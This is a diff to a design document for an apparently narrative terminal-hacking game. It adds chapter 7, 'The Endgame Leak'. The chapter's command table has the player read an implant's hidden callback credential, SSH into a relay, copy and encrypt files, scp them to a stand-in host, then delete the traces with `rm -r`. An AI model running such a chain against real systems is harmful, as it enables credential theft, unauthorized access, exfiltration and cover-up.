@@ -5477,7 +5477,7 @@ Index, countdowns) arrive with their chapter's deepening.
 | 4 | The Nuclear Option (`nuclear-option`) — done as a scaffold | The staging and backup repositories go away under a countdown: plan the order before touching anything (`rm`, `du`, `df`) |
 | 5 | The Voice on the Channel (`impersonation`) — done as a scaffold | No exploit: a conversation. Anchor what you say in the facts already in your notes, and the duty coordinator hands the access over |
 | 6 | Meltdown (`meltdown`) — done as a scaffold | The implant reaches you: triage the processes, watch where it calls home, bring an industrial loop down in an order that keeps it safe |
-| 7 | The Endgame Leak (`endgame-leak`) | Package the handler's operational files (`tar`, `gpg`, checksums), hand them to the press relay, then leave nothing behind |
+| 7 | The Endgame Leak (`endgame-leak`) — done as a scaffold | Package the handler's operational files (`tar`, `gpg`, checksums), hand them to the press relay, then leave nothing behind |
 
 ### Chapter 1 — The Hidden Partition (scaffold)
 
@@ -5647,3 +5647,40 @@ a jump of more than 40 points (held at the previous speed — the
 protection counts a fault); the valve closed while the pump is above
 40 (reverted — cavitation); the loop brought to rest without the
 containment (the chapter stays open).
+
+### Chapter 7 — The Endgame Leak (scaffold)
+
+The same morning, 8:40. The counter-trace crossed 18% (narrated at the
+milestones — the ticking meter arrives with the deepening). The thread
+the trap kept: the relay 203.0.113.9 still honours the beacon's
+callback credential, which sits in the .beacon config the player
+already knows, and the drop behind it holds the handler's own book —
+the runbook, the contacts, the payment splits (the wallet the
+company's ledger paid), and the file with a name in it: Igor Karenin,
+captain, callsign KARENIN. Ghost_Net has set up a press intake
+(198.51.100.250, TEST-NET-2; the account and password are in his
+message). The chain, in the order that keeps it safe: read before you
+copy, copy before you pack, pack before you encrypt, encrypt before
+you send, wipe only after the intake has the bundle.
+
+| Step | Command learnt |
+|---|---|
+| The credential | `sudo cat /var/lib/.sysupdate/.beacon` (the callback line, read to the end this time) |
+| The drop | `ssh 203.0.113.9` (the callback is the password), `cat karenin/captain.txt` |
+| The mirror | `mkdir -p ~/case`, then `scp -r 203.0.113.9:karenin ~/case/` |
+| The proof | `cd ~/case/karenin`, `sha256sum -c SHA256SUMS` |
+| The bundle | `tar -czf ~/case/karenin-archive.tar.gz -C ~/case karenin` |
+| The encryption | `gpg -c ~/case/karenin-archive.tar.gz` (the passphrase asked twice) |
+| The handover | `scp ~/case/karenin-archive.tar.gz.gpg 198.51.100.250:incoming/` |
+| The wipe | `rm -r ~/case`, `sudo rm -r /var/lib/.sysupdate` |
+
+Goal checked on the state: the book mirrored under `~/case`, the
+manifest verified, an encrypted archive at the intake (a readable one
+is not a submission), and the machine cleaned — the case emptied or
+gone, `/var/lib/.sysupdate` gone. The end reads the steps' flags, not
+the files: the wipe that closes the chapter removes the mirror it
+would otherwise re-check. Several solutions: any archive name and any
+passphrase, the mirror at any layout under the case. Expected traps: a
+readable archive at the intake; the wipe that forgets the implant's
+folder; the folder removed with nothing at the intake; the manifest
+checked from the wrong directory (the listed names are relative).
